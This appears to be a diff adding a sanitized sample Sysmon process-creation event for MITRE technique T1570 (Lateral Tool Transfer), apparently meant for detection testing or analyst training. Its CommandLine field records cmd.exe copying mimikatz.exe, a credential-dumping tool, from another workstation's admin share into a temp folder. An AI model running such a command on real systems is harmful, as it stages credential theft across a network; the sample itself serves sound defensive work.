@@ -1,0 +1,46 @@
+<!-- Sample Sysmon EventID 1 - Process Creation -->
+<!-- Technique: T1570 - Lateral Tool Transfer -->
+<!-- Sanitized: real hostnames/IPs/usernames replaced with placeholders -->
+<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'>
+  <System>
+    <Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/>
+    <EventID>1</EventID>
+    <Version>5</Version>
+    <Level>4</Level>
+    <Task>1</Task>
+    <Opcode>0</Opcode>
+    <Keywords>0x8000000000000000</Keywords>
+    <TimeCreated SystemTime='2024-01-15T14:52:17.334Z'/>
+    <EventRecordID>51103</EventRecordID>
+    <Correlation/>
+    <Execution ProcessID='4' ThreadID='124'/>
+    <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+    <Computer>WORKSTATION-16.corp.local</Computer>
+    <Security UserID='S-1-5-18'/>
+  </System>
+  <EventData>
+    <Data Name='RuleName'>-</Data>
+    <Data Name='UtcTime'>2024-01-15 14:52:17.334</Data>
+    <Data Name='ProcessGuid'>{6F708192-6789-8901-2345-678901234567}</Data>
+    <Data Name='ProcessId'>3812</Data>
+    <Data Name='Image'>C:\Windows\System32\cmd.exe</Data>
+    <Data Name='FileVersion'>10.0.19041.1</Data>
+    <Data Name='Description'>Windows Command Processor</Data>
+    <Data Name='Product'>Microsoft® Windows® Operating System</Data>
+    <Data Name='Company'>Microsoft Corporation</Data>
+    <Data Name='OriginalFileName'>Cmd.Exe</Data>
+    <Data Name='CommandLine'>cmd.exe /c copy \\WORKSTATION-15\C$\Users\Public\tools\mimikatz.exe C:\Windows\Temp\mimikatz.exe</Data>
+    <Data Name='CurrentDirectory'>C:\Windows\Temp\</Data>
+    <Data Name='User'>CORP\john.doe</Data>
+    <Data Name='LogonGuid'>{708192A3-789A-9012-3456-789012345678}</Data>
+    <Data Name='LogonId'>0x7f3a9</Data>
+    <Data Name='TerminalSessionId'>1</Data>
+    <Data Name='IntegrityLevel'>High</Data>
+    <Data Name='Hashes'>MD5=8A2122A120E8B763D2EFDE2E3E6ADCA8,SHA256=4D5E6F7A8B9C0D1E2F3A4B5C6D7E8F9A0B1C2D3E4F5A6B7C8D9E0F1A2B3C4D5E</Data>
+    <Data Name='ParentProcessGuid'>{8192A3B4-8901-A012-4567-890123456789}</Data>
+    <Data Name='ParentProcessId'>7632</Data>
+    <Data Name='ParentImage'>C:\Windows\Temp\agent.exe</Data>
+    <Data Name='ParentCommandLine'>agent.exe --move-tools</Data>
+    <Data Name='ParentUser'>CORP\john.doe</Data>
+  </EventData>
+</Event>
